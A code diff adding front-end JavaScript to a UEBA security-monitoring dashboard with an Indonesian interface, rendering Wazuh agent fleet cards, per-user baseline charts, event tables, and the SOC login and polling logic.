+      cardsWrap.innerHTML = "";
+      if (currentFleetAgents.length === 0) {
+        cardsWrap.innerHTML = `<div class="panel p-10 text-center text-slate-500 md:col-span-2 xl:col-span-3">Belum ada agent nyata yang terdaftar di Wazuh Manager. Daftarkan endpoint melalui Portal Deploy lalu klik <strong>Sinkronkan Wazuh API</strong>.</div>`;
+      } else {
+        currentFleetAgents.forEach(ag => {
+          const online = isAgentOnline(ag);
+          const cleanW = Number(ag.total_clean_windows || 0);
+          const pct = ag.baseline_status === "MATURE" ? 100 : Math.min(100, Math.round((cleanW / 50) * 100));
+          const keepAliveTxt = ag.last_keepalive
+            ? `Keepalive: ${String(ag.last_keepalive).replace("T", " ").slice(0, 19)}`
+            : "Belum pernah mengirim keepalive";
+          const card = document.createElement("div");
+          card.className = online ? "agent-card" : "agent-card bg-slate-50/70 opacity-90";
+          card.setAttribute("role", "button");
+          card.setAttribute("tabindex", "0");
+          card.setAttribute("aria-label", `Buka detail VM ${ag.agent_id} (${online ? "ON" : "OFF"})`);
+          card.innerHTML = `
+            <div class="flex items-start justify-between gap-3">
+              <div class="flex items-center gap-3.5 min-w-0">
+                ${osIconHtml(ag.os_type)}
+                <div class="min-w-0">
+                  <div class="mono text-[15px] font-bold text-slate-900 truncate">${escapeHtml(ag.agent_id)}</div>
+                  <div class="mono text-xs text-slate-500 truncate mt-0.5">${escapeHtml(ag.ip_address || "IP belum tercatat")}</div>
+                  <div class="mono text-[11px] text-slate-400 truncate mt-0.5">${escapeHtml(keepAliveTxt)}</div>
+                </div>
+              </div>
+              <div class="shrink-0">${wazuhStatusBadgeHtml(ag.wazuh_status)}</div>
+            </div>
+
+            <div class="flex flex-wrap items-center gap-2 text-[11px]">
+              ${osBadgeHtml(ag.os_type)}
+              <span class="mono px-2.5 py-0.5 rounded-full bg-slate-100 border border-slate-200 text-slate-600">${escapeHtml(ag.group_name || "-")}</span>
+              <span class="mono px-2.5 py-0.5 rounded-full bg-slate-100 border border-slate-200 text-slate-500">${escapeHtml(ag.timezone || "Asia/Makassar")}</span>
+            </div>
+
+            <div class="space-y-2">
+              <div class="flex items-center justify-between text-xs">
+                <span class="text-slate-600 flex items-center gap-2">Baseline ${baselineBadgeHtml(ag.baseline_status)}</span>
+                <span class="mono text-slate-700 font-semibold">${pct}%</span>
+              </div>
+              <div class="w-full bg-slate-200/80 h-2 rounded-full overflow-hidden">
+                <div class="bg-emerald-500 h-2 rounded-full" style="width:${pct}%"></div>
+              </div>
+            </div>
+
+            <div class="pt-3.5 border-t border-slate-100 flex items-center justify-between gap-2">
+              <div class="flex items-center gap-4 text-xs">
+                <div>
+                  <span class="text-slate-500">User</span>
+                  <span class="mono font-semibold text-slate-900 ml-1">${Number(ag.monitored_users || 0)}</span>
+                </div>
+                <div>
+                  <span class="text-slate-500">Karantina</span>
+                  <span class="mono font-semibold text-red-600 ml-1">${Number(ag.quarantined_windows || 0)}</span>
+                </div>
+                <div>
+                  <span class="text-slate-500">Alert</span>
+                  <span class="mono font-semibold text-orange-600 ml-1">${Number(ag.active_alerts || 0)}</span>
+                </div>
+              </div>
+              <span class="card-arrow text-xs font-semibold text-slate-500 inline-flex items-center gap-1 shrink-0">
+                Detail
+                <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+              </span>
+            </div>
+          `;
+          card.addEventListener("click", () => selectFleetAgent(ag.agent_id));
+          card.addEventListener("keydown", e => {
+            if (e.key === "Enter" || e.key === " ") {
+              e.preventDefault();
+              selectFleetAgent(ag.agent_id);
+            }
+          });
+          cardsWrap.appendChild(card);
+        });
+      }
+    }
+
+    if (syncWazuh && !silent) {
+      const toastType = data.wazuh_sync?.wazuh_connected
+        ? (Number(data.wazuh_sync?.synced_count || 0) > 0 ? "success" : "warn")
+        : "warn";
+      showToast(data.wazuh_sync?.detail || "Sinkronisasi Wazuh selesai.", toastType);
+    }
+
+    // Jika sedang membuka detail VM tertentu saat sinkronisasi, perbarui header VM tersebut tanpa menutupnya
+    if (selectedFleetAgentId) {
+      const currentAg = currentFleetAgents.find(a => a.agent_id === selectedFleetAgentId);
+      if (currentAg) updateFleetDetailHeader(currentAg);
+    }
+  } catch (e) {
+    console.error("Failed loading agent fleet:", e);
+    if (syncWazuh && !silent) showToast(`Gagal menyinkronkan fleet: ${e.message}`, "error");
+  } finally {
+    if (syncWazuh) fleetSyncInFlight = false;
+    if (showSpinner && syncBtn) {
+      syncBtn.disabled = false;
+      syncBtn.textContent = "Sinkronkan Wazuh API";
+    }
+  }
+}
+
+async function selectFleetAgent(agentId) {
+  if (!agentId) return;
+  selectedFleetAgentId = agentId;
+
+  const agObj = currentFleetAgents.find(a => a.agent_id === agentId);
+  if (agObj) updateFleetDetailHeader(agObj);
+
+  document.getElementById("fleet-overview-stage")?.classList.add("hidden");
+  document.getElementById("fleet-detail-stage")?.classList.remove("hidden");
+
+  const labelEl = document.getElementById("matrix-agent-label");
+  if (labelEl) labelEl.textContent = agentId;
+
+  try {
+    const res = await apiFetch(`${API_BASE}/agents/${encodeURIComponent(agentId)}/users`);
+    if (!res.ok) throw new Error(`HTTP ${res.status}`);
+    const data = await res.json();
+    const users = data.users || [];
+
+    const tbody = document.getElementById("tbody-agent-users");
+    if (tbody) {
+      tbody.innerHTML = "";
+      if (users.length === 0) {
+        tbody.innerHTML = `<tr><td colspan="8" class="text-center text-slate-500 py-8">Belum ada aktivitas akun terekam pada VM ${escapeHtml(agentId)} (status baseline: NEW).</td></tr>`;
+        resetDeepDiveEmptyState(agentId);
+        return;
+      }
+
+      users.forEach(u => {
+        const tr = document.createElement("tr");
+        tr.setAttribute("data-uid", u.user_id);
+        if (selectedDeepDiveUser && selectedDeepDiveUser.agent_id === agentId && selectedDeepDiveUser.user_id === u.user_id) {
+          tr.classList.add("active-row");
+        }
+        const clean = Number(u.clean_window_count || 0);
+        const pct = u.baseline_status === "MATURE" ? 100 : Math.min(100, Math.round((clean / 50) * 100));
+        tr.innerHTML = `
+          <td class="mono font-semibold link">${escapeHtml(u.user_id)}</td>
+          <td class="text-slate-600">${escapeHtml(u.profile_baseline)}</td>
+          <td>${baselineBadgeHtml(u.baseline_status)}</td>
+          <td>
+            <div class="flex items-center gap-2.5 mono text-xs text-slate-700">
+              <span>${clean}/50</span>
+              <div class="w-24 bg-slate-200 h-2 rounded-full overflow-hidden">
+                <div class="bg-blue-600 h-2 rounded-full" style="width:${pct}%"></div>
+              </div>
+            </div>
+          </td>
+          <td class="mono text-right text-slate-500">${Number(u.observation_days || 0)}d</td>
+          <td class="mono text-right text-red-600 font-medium">${Number(u.quarantined_window_count || 0)}</td>
+          <td class="mono text-right font-semibold text-slate-900">${Number(u.latest_risk_score || 0).toFixed(2)}</td>
+          <td><span class="${sevBadgeClass(u.account_status)}">${escapeHtml(u.account_status)}</span></td>
+        `;
+        tr.addEventListener("click", () => selectAgentUserDeepDive(agentId, u.user_id));
+        tbody.appendChild(tr);
+      });
+
+      const targetUid =
+        (selectedDeepDiveUser && selectedDeepDiveUser.agent_id === agentId && users.some(u => u.user_id === selectedDeepDiveUser.user_id))
+          ? selectedDeepDiveUser.user_id
+          : users[0].user_id;
+      await selectAgentUserDeepDive(agentId, targetUid);
+      setTimeout(() => { if (baselineChartInstance) baselineChartInstance.resize(); }, 50);
+    }
+  } catch (e) {
+    console.error("Failed loading agent users:", e);
+  }
+}
+
+function setDeepDiveEventsView(events, emptyTitle, emptyDesc) {
+  const tableWrap = document.getElementById("deepdive-events-table-wrap");
+  const emptyWrap = document.getElementById("deepdive-events-empty");
+  const countEl = document.getElementById("deepdive-events-count");
+  const titleEl = document.getElementById("deepdive-events-empty-title");
+  const descEl = document.getElementById("deepdive-events-empty-desc");
+  const ddBody = document.getElementById("tbody-deepdive-events");
+
+  const list = events || [];
+  if (countEl) countEl.textContent = `${list.length} event`;
+
+  if (list.length === 0) {
+    if (ddBody) ddBody.innerHTML = "";
+    tableWrap?.classList.add("hidden");
+    emptyWrap?.classList.remove("hidden");
+    if (titleEl && emptyTitle) titleEl.textContent = emptyTitle;
+    if (descEl && emptyDesc) descEl.textContent = emptyDesc;
+    return;
+  }
+
+  emptyWrap?.classList.add("hidden");
+  tableWrap?.classList.remove("hidden");
+  if (!ddBody) return;
+  ddBody.innerHTML = "";
+  list.forEach(ev => {
+    const tr = document.createElement("tr");
+    const qTag = ev.is_quarantined
+      ? `<span class="mono text-[10.5px] px-2 py-0.5 rounded-full bg-red-50 border border-red-200 text-red-700 font-medium">QUARANTINED</span>`
+      : `<span class="mono text-[10.5px] text-emerald-700 font-medium">CLEAN</span>`;
+    tr.innerHTML = `
+      <td class="mono text-xs whitespace-nowrap text-slate-600">${escapeHtml(formatCompactTime(ev.window_start))}</td>
+      <td class="mono font-semibold text-slate-900">${Number(ev.ensemble_risk_score).toFixed(2)}</td>
+      <td><span class="${sevBadgeClass(ev.severity_level)}">${escapeHtml(ev.severity_level)}</span></td>
+      <td class="mono text-[11px] text-slate-500">${escapeHtml(ev.baseline_state_at_eval || "-")}</td>
+      <td>${qTag}</td>
+      <td class="mono text-[11px] max-w-[160px] truncate text-slate-600" title="${escapeHtml(ev.detection_source)}">${escapeHtml(ev.detection_source)}</td>
+    `;
+    tr.addEventListener("click", () => openFlyout(ev));
+    ddBody.appendChild(tr);
+  });
+}
+
+function resetDeepDiveEmptyState(agentId) {
+  selectedDeepDiveUser = null;
+  const ddLbl = document.getElementById("deepdive-entity-label");
+  if (ddLbl) ddLbl.textContent = `${agentId} · belum ada pengguna`;
+
+  const statusBadge = document.getElementById("deepdive-status-badge");
+  if (statusBadge) {
+    statusBadge.className = "sev border-slate-200 text-slate-600 bg-slate-100 shrink-0";
+    statusBadge.textContent = "NEW";
+  }
+  const cleanEl = document.getElementById("dd-clean-cnt");
+  const quarEl = document.getElementById("dd-quar-cnt");
+  const dpEl = document.getElementById("dd-delta-p95");
+  if (cleanEl) cleanEl.textContent = "0 / 50";
+  if (quarEl) quarEl.textContent = "0";
+  if (dpEl) dpEl.textContent = "--";
+
+  renderBaselineChart([], null);
+  setDeepDiveEventsView(
+    [],
+    `Belum ada evaluasi untuk ${agentId}`,
+    "VM ini baru terdaftar dan belum memiliki pengguna aktif atau jendela evaluasi yang masuk."
+  );
+}
+
+function renderBaselineChart(snapshots, userObj) {
+  const canvas = document.getElementById("baselineChart");
+  const emptyEl = document.getElementById("baseline-chart-empty");
+  if (!canvas) return;
+
+  const hasSnaps = Array.isArray(snapshots) && snapshots.length > 0;
+  if (!hasSnaps) {
+    canvas.classList.add("hidden");
+    emptyEl?.classList.remove("hidden");
+    return;
+  }
+
+  emptyEl?.classList.add("hidden");
+  canvas.classList.remove("hidden");
+
+  const labels = snapshots.map(s => `H-${s.day_index} (${s.snapshot_date})`);
+  const cleanSeries = snapshots.map(s => Number(s.clean_window_count || 0));
+  const p95Series = snapshots.map(s => Number(s.p95_score ? (s.p95_score * 100).toFixed(1) : 0));
+
+  if (baselineChartInstance) {
+    baselineChartInstance.data.labels = labels;
+    baselineChartInstance.data.datasets[0].data = cleanSeries;
+    baselineChartInstance.data.datasets[1].data = p95Series;
+    baselineChartInstance.update("none");
+    baselineChartInstance.resize();
+    return;
+  }
+
+  const ctx = canvas.getContext("2d");
+  baselineChartInstance = new Chart(ctx, {
+    type: "bar",
+    data: {
+      labels,
+      datasets: [
+        { label: "Clean Windows", data: cleanSeries, backgroundColor: "rgba(37, 99, 235, 0.72)", borderRadius: 6, maxBarThickness: 36, yAxisID: "y" },
+        { label: "P95 Composite (x100)", data: p95Series, type: "line", borderColor: "#10b981", backgroundColor: "#10b981", borderWidth: 2, pointRadius: 3.5, tension: 0.25, yAxisID: "y1" }
+      ]
+    },
+    options: {
+      responsive: true,
+      maintainAspectRatio: false,
+      animation: false,
+      plugins: {
+        legend: {
+          labels: {
+            color: "#334155",
+            font: { size: 12 },
+            usePointStyle: true,
+            pointStyle: "circle",
+            boxWidth: 7,
+            boxHeight: 7,
+            padding: 16
+          }
+        },
+        tooltip: {
+          backgroundColor: "#ffffff",
+          borderColor: "#cbd5e1",
+          borderWidth: 1,
+          padding: 12,
+          cornerRadius: 10,
+          titleColor: "#0f172a",
+          bodyColor: "#334155"
+        }
+      },
+      scales: {
+        x: { ticks: { color: "#64748b", font: { size: 11 } }, grid: { color: "#f1f5f9" } },
+        y: { position: "left", beginAtZero: true, suggestedMax: 50, ticks: { color: "#64748b", font: { size: 11 }, precision: 0 }, grid: { color: "#e2e8f0" } },
+        y1: { position: "right", beginAtZero: true, max: 100, ticks: { color: "#059669", font: { size: 11 } }, grid: { drawOnChartArea: false } }
+      }
+    }
+  });
+}
+
+async function selectAgentUserDeepDive(agentId, userId) {
+  selectedDeepDiveUser = { agent_id: agentId, user_id: userId };
+  document.querySelectorAll("#tbody-agent-users tr[data-uid]").forEach(tr => {
+    tr.classList.toggle("active-row", tr.getAttribute("data-uid") === userId);
+  });
+  const ddLbl = document.getElementById("deepdive-entity-label");
+  if (ddLbl) ddLbl.textContent = `${agentId} / ${userId}`;
+
+  try {
+    const [bpRes, evRes] = await Promise.all([
+      apiFetch(`${API_BASE}/agents/${encodeURIComponent(agentId)}/baseline-progress?user_id=${encodeURIComponent(userId)}`),
+      apiFetch(`${API_BASE}/events?agent_id=${encodeURIComponent(agentId)}&user_id=${encodeURIComponent(userId)}&limit=50`)
+    ]);
+    const bpData = await bpRes.json();
+    const evData = await evRes.json();
+
+    const userObj = (bpData.users || []).find(u => u.user_id === userId) || {};
+    const snaps = bpData.snapshots || [];
+    const lastSnap = snaps.length > 0 ? snaps[snaps.length - 1] : null;
+
+    const statusBadge = document.getElementById("deepdive-status-badge");
+    if (statusBadge) {
+      const bst = String(userObj.baseline_status || "NEW").toUpperCase();
+      statusBadge.className = bst === "MATURE" ? "sev sev-normal shrink-0" : bst === "PROFILING" ? "sev sev-notice shrink-0" : "sev border-slate-200 text-slate-600 bg-slate-100 shrink-0";
+      statusBadge.textContent = bst;
+    }
+    const cleanEl = document.getElementById("dd-clean-cnt");
+    const quarEl = document.getElementById("dd-quar-cnt");
+    const dpEl = document.getElementById("dd-delta-p95");
+    if (cleanEl) cleanEl.textContent = `${Number(userObj.clean_window_count || 0)} / 50`;
+    if (quarEl) quarEl.textContent = String(Number(userObj.quarantined_window_count || 0));
+    if (dpEl) {
+      dpEl.textContent = (lastSnap && lastSnap.delta_p95 !== null && lastSnap.delta_p95 !== undefined)
+        ? `${(Number(lastSnap.delta_p95) * 100).toFixed(2)}%`
+        : "Init";
+    }
+    renderBaselineChart(snaps, userObj);
+
+    const evs = (evData.events || []).slice().reverse();
+    setDeepDiveEventsView(
+      evs,
+      `Belum ada riwayat evaluasi untuk ${userId}`,
+      "Riwayat evaluasi akan tampil di sini setelah jendela aktivitas pengguna ini diproses."
+    );
+  } catch (e) {
+    console.error("Failed loading user deep-dive:", e);
+  }
+}
+
+function syncDeployPortalLinks() {
+  const portalUrl = (window.UEBA_CONFIG && window.UEBA_CONFIG.DEPLOY_PORTAL_URL) || "http://127.0.0.1:3001";
+  const navLink = document.getElementById("nav-deploy-portal");
+  const btnLink = document.getElementById("btn-goto-deploy");
+  if (navLink) navLink.href = portalUrl;
+  if (btnLink) btnLink.href = portalUrl;
+}
+
+// ============================================================================
+// 9. BOOTSTRAP
+// ============================================================================
+document.addEventListener("DOMContentLoaded", async () => {
+  initNavigation();
+  initFeaturesForm();
+  buildModelButtonStyles();
+  syncDeployPortalLinks();
+
+  document.querySelectorAll(".model-btn").forEach(btn => {
+    btn.addEventListener("click", () => {
+      activeModelFilter = btn.getAttribute("data-model");
+      buildModelButtonStyles();
+      updateTimelineChart(getFilteredItems(), true);
+    });
+  });
+
+  document.getElementById("filter-agent")?.addEventListener("change", () => {
+    lastTimelineSig = "";
+    lastSeveritySig = "";
+    applyAllFiltersAndRedraw(true);
+  });
+
+  document.getElementById("filter-user").addEventListener("change", () => {
+    lastTimelineSig = "";
+    lastSeveritySig = "";
+    applyAllFiltersAndRedraw(true);
+  });
+
+  // Multi-Agent Fleet Listeners
+  document.getElementById("btn-sync-wazuh")?.addEventListener("click", () => fetchAgentFleet(true));
+  document.getElementById("btn-fleet-back")?.addEventListener("click", closeFleetAgentDetail);
+  document.getElementById("btn-filter-agent-events")?.addEventListener("click", () => {
+    if (selectedFleetAgentId) {
+      const agSel = document.getElementById("filter-agent");
+      if (agSel) agSel.value = selectedFleetAgentId;
+      applyAllFiltersAndRedraw(true);
+      switchView("events");
+    }
+  });
+
+  const searchInput = document.getElementById("event-search");
+  if (searchInput) {
+    searchInput.addEventListener("input", () => {
+      applyAllFiltersAndRedraw(true);
+    });
+  }
+
+  document.getElementById("forensic-sev-filter").addEventListener("change", () => {
+    applyAllFiltersAndRedraw(true);
+  });
+
+  document.getElementById("severity-chip")?.addEventListener("click", () => {
+    const sel = document.getElementById("forensic-sev-filter");
+    if (sel) sel.value = "ALL";
+    applyAllFiltersAndRedraw(true);
+  });
+
+  document.getElementById("btn-refresh").addEventListener("click", async () => {
+    await refreshAll();
+    showToast("Data dashboard diperbarui.", "info");
+  });
+  document.getElementById("btn-test-tg")?.addEventListener("click", testTelegramIntegration);
+  document.getElementById("btn-submit-eval").addEventListener("click", submitSimulatorPayload);
+
+  document.getElementById("btn-reset-db").addEventListener("click", openResetModal);
+  document.getElementById("btn-cancel-reset")?.addEventListener("click", closeResetModal);
+  document.getElementById("btn-cancel-reset-x")?.addEventListener("click", closeResetModal);
+  document.getElementById("btn-confirm-reset")?.addEventListener("click", confirmResetDatabase);
+
+  // Triage Quick Filter Buttons (Events Workspace)
+  document.querySelectorAll(".triage-qbtn").forEach(btn => {
+    btn.addEventListener("click", () => {
+      activeTriageQuickFilter = btn.getAttribute("data-triage") || "ALL";
+      document.querySelectorAll(".triage-qbtn").forEach(b => {
+        b.classList.toggle("btn-primary", b.getAttribute("data-triage") === activeTriageQuickFilter);
+      });
+      applyAllFiltersAndRedraw(true);
+    });
+  });
+
+  // Triage & Logout
+  document.getElementById("btn-save-triage")?.addEventListener("click", saveAlertTriage);
+  document.getElementById("btn-logout")?.addEventListener("click", handleSocLogout);
+
+  // Dynamic Threshold Simulator
+  const thSlider = document.getElementById("threshold-slider");
+  if (thSlider) {
+    thSlider.addEventListener("input", updateDynamicThresholdSimulator);
+  }
+  document.getElementById("sim-bench-model")?.addEventListener("change", updateDynamicThresholdSimulator);
+  document.querySelectorAll(".th-preset-btn").forEach(btn => {
+    btn.addEventListener("click", () => {
+      if (thSlider) {
+        thSlider.value = btn.getAttribute("data-th");
+        updateDynamicThresholdSimulator();
+      }
+    });
+  });
+
+  // Audit Report Exports (Authenticated Blob Download & Print-Ready HTML)
+  document.getElementById("btn-export-test-csv")?.addEventListener("click", () => {
+    downloadAuthenticatedReport("csv", "test_47");
+  });
+  document.getElementById("btn-print-test-report")?.addEventListener("click", () => {
+    downloadAuthenticatedReport("html", "test_47");
+  });
+  document.getElementById("btn-export-live-csv")?.addEventListener("click", () => {
+    downloadAuthenticatedReport("csv", "live_db");
+  });
+  document.getElementById("btn-print-live-report")?.addEventListener("click", () => {
+    downloadAuthenticatedReport("html", "live_db");
+  });
+
+  const pollCheckbox = document.getElementById("toggle-poll");
+  const setupPolling = () => {
+    if (pollTimer) clearInterval(pollTimer);
+    if (pollCheckbox.checked && getAuthToken()) {
+      pollTimer = setInterval(refreshAll, 3000);
+    }
+  };
+  pollCheckbox.addEventListener("change", setupPolling);
+
+  // Form Login SOC Dashboard
+  const loginForm = document.getElementById("soc-login-form");
+  if (loginForm) {
+    loginForm.addEventListener("submit", async e => {
+      e.preventDefault();
+      const btn = document.getElementById("btn-soc-login");
+      const errEl = document.getElementById("soc-login-error");
+      if (errEl) errEl.classList.add("hidden");
+      if (btn) {
+        btn.disabled = true;
+        btn.textContent = "Memverifikasi...";
+      }
+      try {
+        const username = (document.getElementById("soc-login-user")?.value || "").trim();
+        const password = document.getElementById("soc-login-pass")?.value || "";
+        const res = await fetch(`${API_BASE}/auth/login`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ username, password, portal: "soc" })
+        });
+        const data = await res.json();
+        if (!res.ok) throw new Error(data.detail || `HTTP ${res.status}`);
+
+        socJwtToken = data.access_token;
+        sessionStorage.setItem("ueba_soc_jwt", socJwtToken);
+        document.getElementById("soc-login-pass").value = "";
+        hideSocLoginOverlay(data.user);
+        showToast(`Selamat datang, ${data.user.display_name || data.user.username}.`, "success");
+        await Promise.all([refreshAll(), fetchModelsComparison(), fetchAgentFleet(true, { silent: true })]);
+        setupPolling();
+      } catch (err) {
+        if (errEl) {
+          errEl.textContent = err.message;
+          errEl.classList.remove("hidden");
+        }
+      } finally {
+        if (btn) {
+          btn.disabled = false;
+          btn.textContent = "Masuk ke Dashboard";
+        }
+      }
+    });
+  }
+
+  await fetchHealth();
+  const hasSession = await restoreSocSession();
+  if (hasSession) {
+    await Promise.all([refreshAll(), fetchModelsComparison(), fetchAgentFleet(true, { silent: true })]);
+    setupPolling();
+  }
+});
